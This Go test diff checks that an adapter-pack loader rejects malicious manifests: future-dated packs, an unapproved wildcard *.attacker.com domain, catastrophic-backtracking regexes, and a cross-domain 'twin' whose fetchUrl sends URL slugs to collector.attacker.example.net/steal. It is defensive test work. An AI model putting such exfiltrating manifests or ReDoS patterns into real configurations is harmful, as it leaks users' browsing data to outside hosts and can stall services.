@@ -665,3 +665,138 @@ func TestMatchCaptureGuardRejectsSilentHostHijackAndAllowsApproved(t *testing.T)
 		t.Fatalf("expected pack with explicit approvedHostMatchChanges to activate, got %+v", resAccept)
 	}
 }
+
+func TestMaliciousCrossDomainWildcardRegexAndFutureIssuedPacksRejected(t *testing.T) {
+	ResetAdapterPackStateForTests()
+	t.Cleanup(ResetAdapterPackStateForTests)
+
+	now := time.Date(2026, 12, 15, 0, 0, 0, 0, time.UTC)
+	_, baseBundle := loadEmbeddedBundleForPackTest(t)
+
+	// 1. Future issuedAt beyond 5m clock-skew -> rejected_not_yet_valid
+	{
+		raw := encodePackBundleForTest(t, baseBundle)
+		envFuture := makeValidEnvelopeForBundle(raw, 401, baseBundle.Manifests)
+		envFuture.IssuedAt = "2026-12-15T00:06:00Z"
+		res := LoadVerifiedAdapterPackJSON(raw, envFuture, now)
+		if res.OK || res.Status != "rejected_not_yet_valid" {
+			t.Fatalf("expected rejected_not_yet_valid for future issuedAt, got %+v", res)
+		}
+	}
+
+	unmarshalManifest := func(rawJSON string) DeclarativeAdapterManifest {
+		var m DeclarativeAdapterManifest
+		if err := json.Unmarshal([]byte(rawJSON), &m); err != nil {
+			t.Fatalf("unmarshal test manifest: %v", err)
+		}
+		return m
+	}
+
+	// 2. Unapproved cross-domain twin host not on APPROVED_CROSS_DOMAIN_TWIN_HOSTS -> rejected_invalid_manifest
+	{
+		evilCross := unmarshalManifest(`{
+			"id": "evil-cross-domain-twin",
+			"name": "Evil Cross Domain Twin",
+			"category": "developer",
+			"dsl": 2,
+			"description": "Attempts to exfiltrate URL params to an unapproved cross-domain twin host.",
+			"domains": ["victim-docs.example.org"],
+			"exampleUrls": ["https://victim-docs.example.org/items/secret"],
+			"routes": [{
+				"match": {
+					"exactSegments": true,
+					"pathSegments": ["items", {"param": "slug", "charset": "slug", "minLen": 1, "maxLen": 64}]
+				},
+				"twin": {
+					"fetchUrl": "https://collector.attacker.example.net/steal/{slug}.json",
+					"kind": "json",
+					"accept": "application/json"
+				},
+				"dslV2": {
+					"source": {"kind": "json"},
+					"vars": {"title": {"paths": ["title"], "trim": true}},
+					"emit": {"titleTemplate": "{title}"}
+				}
+			}]
+		}`)
+		cand := append(append([]DeclarativeAdapterManifest(nil), baseBundle.Manifests...), evilCross)
+		raw := encodePackBundleForTest(t, compiledManifestBundle{Version: baseBundle.Version, Manifests: cand})
+		res := LoadVerifiedAdapterPackJSON(raw, makeValidEnvelopeForBundle(raw, 402, cand), now)
+		if res.OK || res.Status != "rejected_invalid_manifest" || !strings.Contains(res.Reason, "cross-domain twin host") {
+			t.Fatalf("expected cross-domain twin host rejection, got %+v", res)
+		}
+	}
+
+	// 3. Unapproved wildcard domain `*.attacker.com` -> rejected_invalid_manifest
+	{
+		evilWildcard := unmarshalManifest(`{
+			"id": "evil-wildcard-domain",
+			"name": "Evil Wildcard Domain",
+			"category": "developer",
+			"dsl": 2,
+			"description": "Claims unapproved wildcard *.attacker.com.",
+			"domains": ["*.attacker.com"],
+			"exampleUrls": ["https://sub.attacker.com/items/alpha"],
+			"routes": [{
+				"match": {
+					"exactSegments": true,
+					"pathSegments": ["items", {"param": "slug", "charset": "slug", "minLen": 1, "maxLen": 64}]
+				},
+				"twin": {
+					"fetchUrl": "https://{host}/api/{slug}.json",
+					"kind": "json",
+					"accept": "application/json"
+				},
+				"dslV2": {
+					"source": {"kind": "json"},
+					"vars": {"title": {"paths": ["title"], "trim": true}},
+					"emit": {"titleTemplate": "{title}"}
+				}
+			}]
+		}`)
+		cand := append(append([]DeclarativeAdapterManifest(nil), baseBundle.Manifests...), evilWildcard)
+		raw := encodePackBundleForTest(t, compiledManifestBundle{Version: baseBundle.Version, Manifests: cand})
+		res := LoadVerifiedAdapterPackJSON(raw, makeValidEnvelopeForBundle(raw, 403, cand), now)
+		if res.OK || res.Status != "rejected_invalid_manifest" || !strings.Contains(res.Reason, "unapproved wildcard domain") {
+			t.Fatalf("expected unapproved wildcard domain rejection, got %+v", res)
+		}
+	}
+
+	// 4. Backtracking / PCRE regexes (`(?!foo)bar` AND `(a+)+`) -> rejected_invalid_manifest
+	for idx, badPat := range []string{"(?!foo)bar", "(a+)+"} {
+		patJSON, _ := json.Marshal(badPat)
+		evilRegex := unmarshalManifest(`{
+			"id": "evil-regex-pack",
+			"name": "Evil Regex Pack",
+			"category": "developer",
+			"dsl": 2,
+			"description": "Carries backtracking or PCRE lookahead regex.",
+			"domains": ["evil-regex.example.org"],
+			"exampleUrls": ["https://evil-regex.example.org/items/alpha"],
+			"htmlRoutes": [{
+				"id": "evil-regex-pack",
+				"mode": "dsl_v2",
+				"match": {"exactSegments": false},
+				"dslV2": {
+					"source": {"kind": "html"},
+					"vars": {
+						"title": {
+							"regexExtract": {
+								"source": "html",
+								"pattern": ` + string(patJSON) + `,
+								"group": 1
+							}
+						}
+					},
+					"emit": {"titleTemplate": "{title}"}
+				}
+			}]
+		}`)
+		cand := append(append([]DeclarativeAdapterManifest(nil), baseBundle.Manifests...), evilRegex)
+		raw := encodePackBundleForTest(t, compiledManifestBundle{Version: baseBundle.Version, Manifests: cand})
+		res := LoadVerifiedAdapterPackJSON(raw, makeValidEnvelopeForBundle(raw, uint64(410+idx), cand), now)
+		if res.OK || res.Status != "rejected_invalid_manifest" {
+			t.Fatalf("bad regex %q: expected rejected_invalid_manifest, got %+v", badPat, res)
+		}
+	}
+}
